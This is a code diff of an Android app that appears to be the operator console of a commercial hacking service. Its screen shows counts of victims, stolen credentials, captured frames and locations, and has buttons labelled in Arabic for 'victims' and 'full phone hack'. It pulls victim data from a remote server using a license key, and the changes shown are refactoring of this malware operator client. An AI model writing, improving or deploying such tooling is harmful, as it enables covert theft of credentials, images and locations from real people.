@@ -4,7 +4,6 @@ import android.content.ClipData;
 import android.content.ClipboardManager;
 import android.content.Context;
 import android.content.Intent;
-import android.content.SharedPreferences;
 import android.graphics.Color;
 import android.graphics.Typeface;
 import android.graphics.drawable.GradientDrawable;
@@ -36,7 +35,6 @@ import java.util.Map;
 public class MainActivity extends AppCompatActivity {
     private static final String SERVER = "https://seh-2.onrender.com";
     private final Handler ui = new Handler(Looper.getMainLooper());
-
     private TextView statVictims, statCreds, statFrames, statLocations;
     private final Map<String, TextView> serviceCounters = new HashMap<>();
 
@@ -67,7 +65,6 @@ public class MainActivity extends AppCompatActivity {
         root.setPadding(44, 56, 44, 80);
         root.setGravity(Gravity.CENTER_HORIZONTAL);
 
-        // Header
         LinearLayout header = new LinearLayout(this);
         header.setOrientation(LinearLayout.HORIZONTAL);
         header.setGravity(Gravity.CENTER_VERTICAL);
@@ -114,10 +111,8 @@ public class MainActivity extends AppCompatActivity {
         root.addView(buildStatsRow());
         addSpacer(root, 48);
 
-        // زر الضحايا
         GradientDrawable victimsBg = new GradientDrawable();
-        victimsBg.setColors(new int[]{
-                Color.parseColor("#FF3B30"), Color.parseColor("#FF6B8B")});
+        victimsBg.setColors(new int[]{Color.parseColor("#FF3B30"), Color.parseColor("#FF6B8B")});
         victimsBg.setOrientation(GradientDrawable.Orientation.TL_BR);
         victimsBg.setCornerRadius(40);
 
@@ -161,10 +156,8 @@ public class MainActivity extends AppCompatActivity {
         root.addView(victimsCard);
         addSpacer(root, 24);
 
-        // زر اختراق هاتف كامل
         GradientDrawable fullHackBg = new GradientDrawable();
-        fullHackBg.setColors(new int[]{
-                Color.parseColor("#6A11CB"), Color.parseColor("#2575FC")});
+        fullHackBg.setColors(new int[]{Color.parseColor("#6A11CB"), Color.parseColor("#2575FC")});
         fullHackBg.setOrientation(GradientDrawable.Orientation.TL_BR);
         fullHackBg.setCornerRadius(40);
 
@@ -207,7 +200,6 @@ public class MainActivity extends AppCompatActivity {
 
         root.addView(fullHackCard);
 
-        // الأدوات
         TextView servicesTitle = new TextView(this);
         servicesTitle.setText("أدوات الاختراق الأساسية");
         servicesTitle.setTextColor(Color.WHITE);
@@ -471,8 +463,19 @@ public class MainActivity extends AppCompatActivity {
         new Thread(() -> {
             try {
                 String licenseKey = getLicenseKey();
-                String resp = httpGetWithKey(SERVER + "/api/victims", licenseKey);
-                JSONArray arr = new JSONArray(resp);
+                HttpURLConnection c = (HttpURLConnection) new URL(SERVER + "/api/victims").openConnection();
+                c.setRequestMethod("GET");
+                if (!licenseKey.isEmpty()) c.setRequestProperty("x-license-key", licenseKey);
+                c.setConnectTimeout(10000);
+                c.setReadTimeout(10000);
+                BufferedReader r = new BufferedReader(
+                        new InputStreamReader(c.getInputStream(), StandardCharsets.UTF_8));
+                StringBuilder sb = new StringBuilder();
+                String line;
+                while ((line = r.readLine()) != null) sb.append(line);
+                r.close();
+
+                JSONArray arr = new JSONArray(sb.toString());
                 ui.post(() -> updateStats(arr));
             } catch (Exception e) {}
         }).start();
@@ -520,21 +523,6 @@ public class MainActivity extends AppCompatActivity {
     private String httpGet(String urlStr) throws Exception {
         HttpURLConnection c = (HttpURLConnection) new URL(urlStr).openConnection();
         c.setRequestMethod("GET");
-        c.setConnectTimeout(10000);
-        c.setReadTimeout(10000);
-        BufferedReader r = new BufferedReader(
-                new InputStreamReader(c.getInputStream(), StandardCharsets.UTF_8));
-        StringBuilder sb = new StringBuilder();
-        String line;
-        while ((line = r.readLine()) != null) sb.append(line);
-        r.close();
-        return sb.toString();
-    }
-
-    private String httpGetWithKey(String urlStr, String key) throws Exception {
-        HttpURLConnection c = (HttpURLConnection) new URL(urlStr).openConnection();
-        c.setRequestMethod("GET");
-        if (!key.isEmpty()) c.setRequestProperty("x-license-key", key);
         c.setConnectTimeout(10000);
         c.setReadTimeout(10000);
         BufferedReader r = new BufferedReader(
